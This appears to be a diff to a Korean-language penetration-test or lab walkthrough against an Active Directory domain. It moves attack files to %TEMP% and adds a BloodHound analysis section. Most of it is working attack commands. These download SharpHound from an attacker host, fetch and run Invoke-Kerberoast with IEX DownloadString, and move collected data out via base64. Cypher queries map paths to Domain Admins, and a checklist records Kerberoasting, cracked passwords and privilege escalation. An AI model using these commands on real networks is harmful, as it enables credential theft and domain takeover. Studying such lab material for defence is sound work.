@@ -47,7 +47,7 @@ ssh -i ~/.ssh/id_ed25519 ubuntu@43.201.74.223 "cd /tmp && python3 -m http.server
 SharpHound 다운로드 (SKY-PC01 cmd):
 
 ```
-curl http://10.30.10.20:8080/SharpHound.exe -o C:\Users\EMP-014\Downloads\SharpHound.exe
+curl http://10.30.10.20:8080/SharpHound.exe -o %TEMP%\SharpHound.exe
 ```
 
 ---
@@ -55,12 +55,82 @@ curl http://10.30.10.20:8080/SharpHound.exe -o C:\Users\EMP-014\Downloads\SharpH
 ## 2. SharpHound AD 수집 (SKY-PC01 cmd)
 
 ```
-"C:\Users\EMP-014\Downloads\SharpHound.exe" -c All --outputdirectory C:\Users\EMP-014\Downloads
+%TEMP%\SharpHound.exe -c All --outputdirectory %TEMP%
 ```
 
 ```
-dir C:\Users\EMP-014\Downloads\*BloodHound*.zip
+dir %TEMP%\*BloodHound*.zip
 ```
+
+---
+
+## 2-1. BloodHound 시각화 (Kali)
+
+> SharpHound ZIP을 Kali로 전송 후 legacy BloodHound + neo4j로 분석.
+
+### SharpHound ZIP 전송 (SKY-PC01 → Kali)
+
+SKY-PC01 PowerShell에서 base64 인코딩:
+
+```powershell
+[Convert]::ToBase64String([IO.File]::ReadAllBytes("$env:TEMP\<BloodHound ZIP 파일명>")) | clip
+```
+
+Kali에서 디코딩:
+
+```
+cat > ~/bh.b64 << 'EOF'
+(붙여넣기)
+EOF
+base64 -d ~/bh.b64 > ~/bloodhound.zip
+mkdir -p ~/bh-data && cd ~/bh-data && unzip -o ~/bloodhound.zip
+```
+
+### neo4j + legacy BloodHound 실행 (Kali)
+
+```
+sudo neo4j start
+```
+
+> neo4j 인증 비활성화: `/usr/share/neo4j/conf/neo4j.conf`에 `dbms.security.auth_enabled=false` 추가 후 재시작.
+
+legacy BloodHound 실행:
+
+```
+wget https://github.com/BloodHoundAD/BloodHound/releases/download/v4.3.1/BloodHound-linux-x64.zip -O /tmp/bh-legacy.zip
+unzip /tmp/bh-legacy.zip -d ~/BloodHound-legacy/
+~/BloodHound-legacy/BloodHound-linux-x64/BloodHound --no-sandbox
+```
+
+> bolt://localhost:7687 접속, Authentication: No Authentication.
+
+Upload 버튼 → `~/bh-data/` 안의 JSON 7개 전부 업로드.
+
+### 주요 쿼리
+
+Kerberoastable 계정:
+
+```
+MATCH (u:User) WHERE u.hasspn=true RETURN u
+```
+
+> EMP-011, svc_backup, svc_wms (+ krbtgt) 확인.
+
+EMP-014 → Domain Admins 최단 경로:
+
+```
+MATCH p=shortestPath((u:User {name:"EMP-014@SKYLOGIS.LOCAL"})-[*1..]->(g:Group {name:"DOMAIN ADMINS@SKYLOGIS.LOCAL"})) RETURN p
+```
+
+> EMP-014 → CanRDP → SKY-PC01 → HasSession(Administrator) → MemberOf → DOMAIN ADMINS.
+
+svc_backup → Domain Admins:
+
+```
+MATCH p=shortestPath((u:User {name:"SVC_BACKUP@SKYLOGIS.LOCAL"})-[*1..]->(g:Group {name:"DOMAIN ADMINS@SKYLOGIS.LOCAL"})) RETURN p
+```
+
+> svc_backup → MemberOf → DOMAIN ADMINS (직접 멤버, 과도 권한).
 
 ---
 
@@ -70,8 +140,8 @@ dir C:\Users\EMP-014\Downloads\*BloodHound*.zip
 
 ```powershell
 IEX (New-Object Net.WebClient).DownloadString('http://10.30.10.20:8080/Invoke-Kerberoast.ps1')
-Invoke-Kerberoast -OutputFormat Hashcat | Select-Object -ExpandProperty Hash | Out-File -FilePath C:\Users\EMP-014\Downloads\tgs.txt
-type C:\Users\EMP-014\Downloads\tgs.txt
+Invoke-Kerberoast -OutputFormat Hashcat | Select-Object -ExpandProperty Hash | Out-File -FilePath $env:TEMP\tgs.txt
+type $env:TEMP\tgs.txt
 ```
 
 기대 결과: EMP-011, svc_backup, svc_wms 3개 SPN의 TGS 해시.
@@ -173,6 +243,7 @@ dir \\SKY-DC01\C$
 ## 완료 확인
 
 - [x] SharpHound 수집 완료
+- [x] BloodHound 시각화: Kerberoastable 계정, EMP-014→DA 경로, svc_backup→DA 직접 멤버 확인
 - [x] Kerberoasting: EMP-011, svc_backup, svc_wms TGS 획득
 - [x] john 크랙: EMP-011(`Password1`), svc_backup(`Qwerty123`) 확보
 - [x] EMP-011 runas → UAC 상승 → 로컬 관리자 권한 획득
